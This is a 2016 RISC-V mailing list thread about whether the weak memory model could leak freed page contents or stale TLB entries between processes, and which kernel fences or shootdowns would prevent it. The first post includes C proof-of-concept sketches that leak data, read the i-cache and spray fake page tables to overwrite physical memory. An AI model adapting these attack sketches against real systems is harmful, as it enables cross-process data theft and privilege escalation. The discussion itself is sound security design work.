@@ -1,0 +1,493 @@
+---
+title: RISC-V Memory Ordering, Page-Table Walks, and Kernel Isolation
+topic: Computer Architecture
+author: 4 participants
+origin: isa-dev
+---
+From: Stefan O'Rear
+Subject: Possible implications of the weak RISC-V memory model for security on Linux and other kernels?
+Date: 2016-08-13T07:08:10+00:00
+Message-ID: <gg-isa-dev-Va2bE2kf7uw-TJSvERfNCwAJ@groups.google.com>
+
+Is it generally known that RISC-V's memory model is weaker than anything in
+current wide use with Linux, and is at a high level the same as Alpha, as it
+permits reordering of dependent reads?
+
+Thinking about the behavior of allocation-time page zeroing in an environment
+with caches that reorder dependent reads, I have the impression that the current
+RISC-V Linux port is not quite doing enough to prevent reordered memory accesses
+from exposing the contents of freed pages.  I am not sure if this impression is
+accurate, so I'd like some more opinions on this.  This message is written from
+the perspective of Linux but I think it is applicable to any kernel which
+implements page-based virtual memory shared between mutually untrusting users.
+
+POSIX expects any page allocated to a process to be filled with zeros; this can
+be done at free time, at allocate time, or anywhere in between. Linux zeros at
+allocation; since the zeroing is done in thread context the calling thread is
+guaranteed to not see the page's old data in any reasonable memory model.
+However, if *another* thread in the same process immediately attempts to read
+the newly allocated thread, the memory model and the kernel must collaborate to
+avoid exposing data from the page's previous owner.
+
+Since a zeroed page's address only becomes visible to other threads after being
+written into the page table, I think address dependency barriers as implemented
+by ARM and PowerPC (side note: does anyone have a reference for how these are
+actually implemented?) are sufficient to prevent visibility of freed data, if
+the allocating thread executes a write barrier between zeroing and creating the
+PTE (which Linux does).
+
+As RISC-V does not guarantee ordering with address dependency, it appears that a
+kernel which wants to run on arbitrary RISC-V implementations must proactively
+shoot down stale cached data, by doing an inter-processor interrupt with the
+effect of a `fence r,rw; fence.i; sfence.vm x0` after any time pages are zeroed.
+Linux does not do this (including on Alpha, which would theoretically also
+require it?), leading to three anomalies discussed below *if* the the CPU
+reorders memory aggressively enough.
+
+(If this is correct, then the question becomes how to minimize the cost of the
+shootdown.  For now I'm more interested in "if" though.)
+
+## On page zeroing
+
+```
+volatile char bss[1 << 28];
+volatile int faulted;
+
+void thread_a() {
+    for (int poke = 0; poke < sizeof(bss); poke += 4096) {
+        bss[poke] = 1;
+        faulted = poke;
+    }
+}
+
+void thread_b() {
+    while (1) {
+        char read = bss[faulted + 2048];
+        assert(read == 0);
+    }
+}
+
+void victim() {
+    while (1) {
+        char* page = mmap(0, 4096, PROT_READ|PROT_WRITE,
+            MAP_PRIVATE|MAP_ANONYMOUS, -1, 0);
+        page[2048] = 1;
+        munmap(page, 4096);
+    }
+}
+```
+
+This is the easiest case to exploit but also the easiest to mitigate, as
+`fence r,rw` suffices.
+
+Thread A repeatedly allocates pages (Linux does page allocation on first write,
+other kernels do allocation at different times but the code can be adapted).
+Each time `faulted` is updated, thread B eventually learns this, but since there
+are no fence instructions here, the subsequent read in thread B might return
+arbitrarily stale data.
+
+Thread B does two significant reads; one of the page table to get the newly
+allocated page, and one for the data of the new page. If the first read sees the
+new page, but the second read returns stale data from a cache, this can leak
+data from the victim thread (which could be another process running with another
+user ID) to thread B.
+
+## Hiding in the i-cache
+
+This is trickier because it requires the victim's pages to contain something
+resembling valid instructions, and since realistic implementations will not
+speculatively load random lines into I$ the victim must also have executed the
+code; that makes this less useful for general exfiltration, but could be
+theoretically be used against JITs or as a covert channel.  On the other hand it
+is much more expensive to mitigate because of the requirement for an i-cache
+shootdown.
+
+W^X complicates this if enabled in the kernel.  I suspect it can be worked
+around but haven't worked out the details.  Also, there's potential for a lot of
+weirdness here if a page with unexpected content is mapped.
+
+```
+volatile char bss[1 << 28];
+volatile int faulted;
+
+void thread_a() {
+    mprotect(bss, sizeof(bss), PROT_READ|PROT_WRITE|PROT_EXEC);
+    /* allocate pages and signal to thread B without fences */
+    for (int poke = 0; poke < sizeof(bss); poke += 4096) {
+        bss[poke] = 1;
+        faulted = poke;
+    }
+}
+
+volatile jmp_buf onill;
+void illhand(int signo) {
+    longjmp(onill, 1);
+}
+
+void thread_b() {
+    mprotect(bss, sizeof(bss), PROT_READ|PROT_WRITE|PROT_EXEC);
+    /* we need to recover from invalid instruction faults */
+    struct sigaction sa;
+    sa.sa_handler = illhand;
+    sa.sa_mask = 0;
+    sa.sa_flags = 0;
+    sigaction(SIGILL, &sa, 0);
+
+    while (1) {
+        if (!setjmp(onill)) {
+            int secret = ((int(*)())(bss + faulted + 2048))();
+            assert(0);
+        }
+        /* if the victim line wasn't resident in i-cache, we'll
+           most likely execute 0 and trap SIGILL, try again */
+        /* or, we just jumped into a dirty page from something
+           other than the designated victim, and execution is
+           now entirely off the rails. */
+    }
+}
+
+void victim() {
+    while (1) {
+        char* page = mmap(0, 4096, PROT_READ|PROT_WRITE|PROT_EXEC,
+            MAP_PRIVATE|MAP_ANONYMOUS, -1, 0);
+        /* addi x10, x0, 42; jalr x0, 0(x1) */
+        memcpy(page+2048, "\x13\x05\xa0\x02" "\x67\x80\x00\x00", 8);
+        ((int(*)())(page+2048))();
+        /* our secret data is now in I$ */
+        munmap(page, 4096);
+    }
+}
+```
+
+## sfence.vm and overwriting physical memory
+
+This is a special case where the stale memory view is the TLB.  On plausible
+implementations (TLB is loaded from D$ and only for page table walking, no
+other reason), this can be mitigated with an interprocessor `fetch r,rw`.  In
+the most general case allowed by the RISC-V spec, interprocessor `sfence.vm` is
+required here, but since page table allocation is much rarer than page
+allocation that might be fine.
+
+We're not going to do exfiltration here; if we can get the receiver thread to
+treat stale user-mode data as a page table, then we can be much more ambitious
+and try to write arbitrary physical memory.
+
+```
+/* attack parameters */
+const uintptr_t attack_address = 0x8000000;
+/* assumes old value at this address is non-zero */
+const uintptr_t new_value = 42;
+
+void thread_a() {
+    /* spray memory with fake page tables */
+    while (1) {
+        uintptr_t* page = mmap(0, 4096, PROT_READ|PROT_WRITE,
+            MAP_PRIVATE|MAP_ANONYMOUS, -1, 0);
+        for (int i = 0; i < 4096 / sizeof(uintptr_t); i++) {
+            page[i] = attack_address | 0xFF; /* DAGURWXV */
+        }
+        munmap(page, 4096);
+    }
+}
+
+volatile uintptr_t* volatile vaddr;
+void thread_b() {
+    /* allocate fresh page tables */
+    while (1) {
+        vaddr = mmap(0, 4096*(4096/sizeof(uintptr_t)), PROT_READ,
+            MAP_PRIVATE|MAP_ANONYMOUS, -1, 0);
+        int get = *vaddr; /* allocates page table, writes to PMD */
+    }
+}
+
+void thread_c() {
+    while (1) {
+        /* we have learned through a data race on the PMD an address for a
+           freshly allocated and zeroed page table.  except that any given
+           PTE might be stale data written by thread_a. */
+        if (vaddr != 0 && *vaddr != 0) {
+            /* oops.  we can only get here if we just read a mapping
+               into the TLB from one of the fake page tables;
+               *vaddr aliases attack_address, and we're assuming the
+               legitimate value was non-zero */
+            *vaddr = new_value;
+            assert(0);
+        }
+    }
+}
+```
+<!-- horizontal-rule -->
+
+From: Andrew Waterman
+Subject: Re: [isa-dev] Possible implications of the weak RISC-V memory model for security on Linux and other kernels?
+Date: 2016-08-20T07:02:55+00:00
+Message-ID: <gg-isa-dev-Va2bE2kf7uw-SHG5Vj_vAQAJ@groups.google.com>
+
+Pardon the terse response to an important topic.
+
+The RISC-V memory model is underspecified.  Ongoing efforts aim to
+tighten it up.
+
+It's hard to discuss these specific cases without an operational model
+of RISC-V harts, but I expect such a model will ultimately stipulate
+that RAW hazards between instructions imply the corresponding memory
+ordering constraints you'd expect.
+
+> --
+> You received this message because you are subscribed to the Google Groups "RISC-V ISA Dev" group.
+> To unsubscribe from this group and stop receiving emails from it, send an email to isa-dev+u...@groups.riscv.org.
+> To post to this group, send email to isa...@groups.riscv.org.
+> Visit this group at https://groups.google.com/a/groups.riscv.org/group/isa-dev/.
+
+> To view this discussion on the web visit https://groups.google.com/a/groups.riscv.org/d/msgid/isa-dev/CADJ6UvO1Tw1f7rQKJZoBbXhshVbxtSjGV3FdR1JJLtYyVO_9Ww%40mail.gmail.com.
+<!-- horizontal-rule -->
+
+From: Andrew Lutomirski
+Subject: Re: Possible implications of the weak RISC-V memory model for security on Linux and other kernels?
+Date: 2016-10-05T15:33:05+00:00
+Message-ID: <gg-isa-dev-Va2bE2kf7uw-DicOR8MpEAAJ@groups.google.com>
+
+I may be biased by my x86 experience, but I think the problem is worse than your post suggests.
+
+> On Saturday, August 13, 2016 at 12:08:13 AM UTC-7, sorear2 wrote:
+> Since a zeroed page's address only becomes visible to other threads after being
+
+> written into the page table
+
+I don't think that the zeroed page's address' visibility is relevant, unfortunately.
+
+CPU A:
+
+ - call mmap()
+   - zero a page.
+   - fence?
+   - write a PTE.
+
+CPU B:
+
+ - Access the page.
+
+CPU B has a decent chance of getting an exception, but suppose it gets lucky and waits long enough before reading the page that it doesn't get an exception.  What does it see?  What TLB entry is created?
+
+I think that CPU A is going to need that fence (as a w,w fence) regardless of what the final RISC-V memory model says, but there are no relevant fence instructions or explicit dependencies at all on CPU B to synchronize with it.  Unless I'm missing something (and I have no idea how Alpha deals with it), there are only two ways to make this safe.  Either CPU A needs to send an IPI before writing a PTE (please, please don't do that.  TLB flush IPIs are bad enough (and RISC-V should consider following ARM64's lead and adding a non-IPI way to handle this), but TLB population IPIs would be far worse), or the CPU should implicitly order all accesses involved in TLB fills.  That is, reads of higher-level paging structures should be ordered before reads of lower-level paging structures, and reads of the final PTE should be ordered before any reads or writes that use the TLB entry that gets filled.
+
+I don't think there's any need to order the first read involved in the TLB fill with anything prior -- even x86 permits fully speculative TLB fills, and I don't think it's ever caused a problem. *
+
+* Maybe it has.  CPU A could create a cacheable mapping of memory that can't be safely cached and then destroy the mapping without accessing it at all.  CPU B could, in theory, speculatively load the translation and fetch the cache line.  Boom.  I've never heard of this happening.  On the other hand, I haven't been involved in this stuff when old enough CPUs that had fragile enough cache coherency schemes to care were still common.
+<!-- horizontal-rule -->
+
+From: Stefan O'Rear
+Subject: Re: [isa-dev] Re: Possible implications of the weak RISC-V memory model for security on Linux and other kernels?
+Date: 2016-10-08T04:32:25+00:00
+Message-ID: <gg-isa-dev-Va2bE2kf7uw-D9fc-HPxEAAJ@groups.google.com>
+
+> On Wed, Oct 5, 2016 at 8:33 AM, Andrew Lutomirski <aml...@gmail.com> wrote:
+> CPU B has a decent chance of getting an exception, but suppose it gets lucky
+> and waits long enough before reading the page that it doesn't get an
+> exception.  What does it see?  What TLB entry is created?
+
+I didn't mention this, but I already said you need page table
+population IPIs, and if you're doing that you might as well also have
+population IPIs for PGD, PMD, PUD which handles this.  Yucky, but with
+the "RAW dependencies" change I've mentioned a couple times today it
+goes away.
+
+> I think that CPU A is going to need that fence (as a w,w fence) regardless
+> of what the final RISC-V memory model says, but there are no relevant fence
+> instructions or explicit dependencies at all on CPU B to synchronize with
+> it.  Unless I'm missing something (and I have no idea how Alpha deals with
+> it), there are only two ways to make this safe.  Either CPU A needs to send
+
+There's a comment in the kernel source which implies that the TLB fill
+PALcode on Alpha contains the necessary acquire fences.
+
+> an IPI before writing a PTE (please, please don't do that.  TLB flush IPIs
+> are bad enough (and RISC-V should consider following ARM64's lead and adding
+> a non-IPI way to handle this), but TLB population IPIs would be far worse),
+> or the CPU should implicitly order all accesses involved in TLB fills.  That
+> is, reads of higher-level paging structures should be ordered before reads
+> of lower-level paging structures, and reads of the final PTE should be
+> ordered before any reads or writes that use the TLB entry that gets filled.
+
+The page table walk is an address dependency chain so it falls out of
+the address dependency change.  Would be good to be explicit in the
+documentation of course.
+
+> I don't think there's any need to order the first read involved in the TLB
+> fill with anything prior -- even x86 permits fully speculative TLB fills,
+> and I don't think it's ever caused a problem. *
+
+Here's one way it could break: a single-threaded process on hart A
+maps a file, unmaps it and maps something else (Linux elides TLB
+shootdown on munmap for single-threaded processes, right?), gets put
+to sleep and then migrated to another hart B.  If hart B is allowed to
+speculatively fill TLBs with no constraints whatsoever, then hart B
+might have a stale copy of the process' first mapping, despite never
+having seen the SPTBR value before.  I think this might be addressable
+by forcing SFENCE.VM the first time a given hart schedules a given
+process, though.
+
+Speculative instruction caching is potentially worse; a programmer
+might assume you can allocate a zeroed page, write instructions into
+it, and jump, but the processor is allowed to speculatively cache the
+zeros in the page and trap an illegal instruction on the jump if you
+don't include a FENCE.I.  You can't even fix this up in a SIGILL
+handler because you might be using the C extension, and misaligned
+32-bit instructions are not fetched atomically so you might wind up
+with _half_ of an instruction speculatively cached as zero, which
+won't always make it invalid.
+
+Also, the kernel needs to do a global FENCE.I shootdown when it zeros
+a page, just in case the page's previous owner wrote sensitive
+instructions in it.  On Rocket FENCE.I is implemented by throwing out
+the entire 32KB first-level I-cache; I think that could get expensive
+to do for every hart once per clear_page but I don't feel my intuition
+is reliable here.
+
+-s
+<!-- horizontal-rule -->
+
+From: Jacob Bachmeyer
+Subject: Re: [isa-dev] Re: Possible implications of the weak RISC-V memory model for security on Linux and other kernels?
+Date: 2016-10-10T03:14:49+00:00
+Message-ID: <gg-isa-dev-Va2bE2kf7uw-kv7dAWGKEQAJ@groups.google.com>
+
+> Stefan O'Rear wrote:
+> Also, the kernel needs to do a global FENCE.I shootdown when it zeros
+> a page, just in case the page's previous owner wrote sensitive
+> instructions in it.  On Rocket FENCE.I is implemented by throwing out
+> the entire 32KB first-level I-cache; I think that could get expensive
+> to do for every hart once per clear_page but I don't feel my intuition
+> is reliable here.
+>
+
+Why would this be needed?  FENCE.I only ensures that instruction fetch
+will see data stores; there is no way to read the I-cache into registers
+or write its contents to data memory.  Further, if the mapping was not
+executable, then the page cannot be in the I-cache at all.  So at least
+data pages will not need this.
+
+How can "sensitive instructions" even exist?  What are "sensitive
+instructions"?  How could this lead to an exploit with any more chance
+of success than accessing a supervisor address over and over and hoping
+for a bit-error loading the TLB?
+
+-- Jacob
+<!-- horizontal-rule -->
+
+From: Stefan O'Rear
+Subject: Re: [isa-dev] Re: Possible implications of the weak RISC-V memory model for security on Linux and other kernels?
+Date: 2016-10-10T03:31:26+00:00
+Message-ID: <gg-isa-dev-Va2bE2kf7uw-3DjmT0mLEQAJ@groups.google.com>
+
+> On Sun, Oct 9, 2016 at 8:14 PM, Jacob Bachmeyer <jcb6...@gmail.com> wrote:
+> Stefan O'Rear wrote:
+>>
+>> Also, the kernel needs to do a global FENCE.I shootdown when it zeros
+>> a page, just in case the page's previous owner wrote sensitive
+>> instructions in it.  On Rocket FENCE.I is implemented by throwing out
+>> the entire 32KB first-level I-cache; I think that could get expensive
+>> to do for every hart once per clear_page but I don't feel my intuition
+>> is reliable here.
+>>
+>
+>
+> Why would this be needed?  FENCE.I only ensures that instruction fetch will
+> see data stores; there is no way to read the I-cache into registers or write
+> its contents to data memory.
+
+You can read the contents of the I-cache by jumping into it and getting lucky.
+
+> Further, if the mapping was not executable,
+> then the page cannot be in the I-cache at all.  So at least data pages will
+> not need this.
+
+This is "common sense", which is not the same as "actually specified".
+The spec does not forbid an implementation from doing speculative
+I-cache loads against X=0 pages and later using the stale cached data
+after an X=1 PTE is loaded.  X bit is only required to check at
+execute time, not load-from-RAM time.
+
+My current favorite example of what can elude even relatively mature
+memory models is the "out-of-thin-air problem",
+https://isocpp.org/files/papers/N3710.html .  This stuff is slippery
+in a way that very few things are outside of
+foundations-of-mathematics.
+
+>
+> How can "sensitive instructions" even exist?  What are "sensitive
+> instructions"?
+
+Bit patterns which, when executed as instructions by some process,
+reveal information to that process.
+
+> How could this lead to an exploit with any more chance of
+> success than accessing a supervisor address over and over and hoping for a
+> bit-error loading the TLB?
+
+Never bet against the creativity of exploit authors.  I have seen
+"hoping for a bit error" turned into a working exploit.
+
+-s
+<!-- horizontal-rule -->
+
+From: Andrew Lutomirski
+Subject: Re: [isa-dev] Re: Possible implications of the weak RISC-V memory model for security on Linux and other kernels?
+Date: 2016-10-10T04:09:58+00:00
+Message-ID: <gg-isa-dev-Va2bE2kf7uw-HhmrGmONEQAJ@groups.google.com>
+
+> On Oct 9, 2016 8:31 PM, "Stefan O'Rear" <sor...@gmail.com> wrote:
+
+>
+
+> On Sun, Oct 9, 2016 at 8:14 PM, Jacob Bachmeyer <jcb6...@gmail.com> wrote:
+
+> > Further, if the mapping was not executable,
+
+> > then the page cannot be in the I-cache at all.  So at least data pages will
+
+> > not need this.
+
+>
+
+> This is "common sense", which is not the same as "actually specified".
+
+> The spec does not forbid an implementation from doing speculative
+
+> I-cache loads against X=0 pages and later using the stale cached data
+
+> after an X=1 PTE is loaded.  X bit is only required to check at
+
+> execute time, not load-from-RAM time.
+
+>
+
+It's a little worse.  Suppose I map a page X, then execute from it, then unmap it, change the contents, and map it again.  The CPU has to notice the new contents somehow.
+
+This isn't even just an exploit issue.  This could go wrong entirely by accident.
+<!-- horizontal-rule -->
+
+From: Stefan O'Rear
+Subject: Re: [isa-dev] Re: Possible implications of the weak RISC-V memory model for security on Linux and other kernels?
+Date: 2016-10-10T04:30:39+00:00
+Message-ID: <gg-isa-dev-Va2bE2kf7uw-_qqJ9YSOEQAJ@groups.google.com>
+
+I think this is why the kernel flushes the icache on [most PTE populations][1].
+
+[1] https://github.com/torvalds/linux/blob/24532f768/mm/memory.c#L3030
+
+The RISC-V port seems to be using the asm-generic definition of
+flush_icache_page, which is a no-op macro.  I can't say with certainty
+that's wrong, but it seems weird.
+
+It occurs to me fence.i can be deferred from page zeroing until the
+first time a page is mapped X=1; as long as the page is X=0 stale data
+in the i-cache is unobservable.
+
+(Do implementations correctly handle misaligned instructions extending
+from an X=1 page into an X=0 page?)
+
+We may wind up with a world where most high-performance
+implementations have coherent I-caches.  Unclear.
+
+-s
